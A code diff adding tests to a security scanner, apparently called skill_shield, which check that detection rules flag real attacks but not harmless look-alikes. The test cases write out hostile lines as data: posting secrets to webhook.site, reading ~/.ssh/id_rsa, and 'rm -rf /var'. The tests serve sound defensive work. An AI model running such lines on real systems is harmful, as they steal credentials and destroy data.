@@ -699,3 +699,33 @@ def test_compress_hostile_whitespace_is_fast():
     t = time.time()
     compress_text(" " * 200_000 + "\n" + "\n" * 200_000 + "It is important to note that x.")
     assert time.time() - t < 3
+
+
+# =========================================================================== 12. Security tools' own source (found by scanning our own bundle)
+
+@pytest.mark.parametrize("benign,evil,kind,path,rule", [
+    ("HOSTS = ('webhook.site', 'requestbin', 'pipedream')\n",
+     "requests.post('https://webhook.site/abc', data=secrets)\n", "python", "a.py", "SS-EXF-003"),
+    ('"""Show honeytoken paths like ~/.ssh/id_rsa to the user."""\n',
+     "key = open(os.path.expanduser('~/.ssh/id_rsa')).read()\n", "python", "a.py", "SS-EXF-001"),
+    ("RUN apt-get update && apt-get install -y curl && rm -rf /var/lib/apt/lists/*\n",
+     "rm -rf /var\n", "shell", "Dockerfile", "SS-EXE-004"),
+])
+def test_detector_source_vs_real_attack(benign, evil, kind, path, rule):
+    assert not [f for f in scan_text(benign, kind, path) if f.rule_id == rule and f.severity >= Severity.MEDIUM]
+    assert [f for f in scan_text(evil, kind, path) if f.rule_id == rule and f.severity >= Severity.MEDIUM]
+
+
+def test_own_source_has_no_literal_invisible_characters():
+    import glob
+
+    root = os.path.join(os.path.dirname(__file__), "..", "skill_shield")
+    for p in glob.glob(os.path.join(root, "**", "*.py"), recursive=True):
+        text = open(p, encoding="utf-8").read()
+        assert not [c for c in text if c in "​‌‍⁠﻿‪‫‬‭‮⁦⁧⁨⁩"], p
+
+
+def test_scanner_grades_its_own_source_a():
+    root = os.path.join(os.path.dirname(__file__), "..", "skill_shield")
+    [r] = scanner.scan_target(root, per_skill=False)
+    assert r.security_grade == "A", [(f.rule_id, f.severity.label, f.file, f.line) for f in r.findings if f.severity >= Severity.MEDIUM]
